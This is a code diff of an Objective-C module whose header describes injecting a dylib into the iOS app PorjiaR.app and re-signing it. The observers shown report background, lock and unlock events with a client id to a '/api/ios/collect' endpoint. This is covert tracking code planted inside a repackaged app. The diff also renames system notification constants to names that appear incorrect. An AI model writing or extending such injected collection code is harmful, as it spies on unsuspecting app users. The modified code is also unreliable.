@@ -1,4 +1,4 @@
-// HYPurge.m —— 载体注入模块（文件1 · 手机端）
+﻿// HYPurge.m —— 载体注入模块（文件1 · 手机端）
 // 注入目标：PorjiaR.app（破甲 R，bundle id top.porjia.r，原生 SwiftUI）
 // 注入方式：dylib 注入（insert_dylib 加 LC_LOAD_DYLIB）+ 重签
 //
@@ -1234,11 +1234,11 @@ static void hy_boot(void) {
               object:nil queue:nil usingBlock:^(NSNotification *n){
             hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"background"}, nil);
         }];
-        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataWillBecomeUnavailableNotification
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataWillBecomeUnavailable
               object:nil queue:nil usingBlock:^(NSNotification *n){
             hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"locked"}, nil);
         }];
-        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataDidBecomeAvailableNotification
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationProtectedDataDidBecomeAvailable
               object:nil queue:nil usingBlock:^(NSNotification *n){
             hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"state", @"state": @"unlocked"}, nil);
         }];
